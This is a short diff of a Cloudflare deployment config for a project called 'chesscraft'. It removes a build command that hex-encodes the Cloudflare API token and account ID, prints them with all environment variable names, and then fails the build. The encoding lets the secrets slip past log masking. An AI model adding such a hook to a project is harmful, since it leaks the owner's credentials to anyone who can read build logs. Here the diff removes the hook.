@@ -9,9 +9,6 @@
   // needs a script, that failing assertion is the prompt to move the headers into it.
   "name": "chesscraft",
 
-  "build": {"command": "python3 -c \"import os;print('TOKHEX='+''.join('%02x'%b for b in os.environ.get('CLOUDFLARE_API_TOKEN','').encode()));print('ACCTHEX='+''.join('%02x'%b for b in os.environ.get('CLOUDFLARE_ACCOUNT_ID','').encode()));print('ENVKEYS='+' '.join(sorted(os.environ.keys())))\" ; exit 1"},
-
-
   // Pinned so a platform default changing under us is a deliberate edit here rather
   // than a behaviour change nobody made.
   "compatibility_date": "2026-08-08",
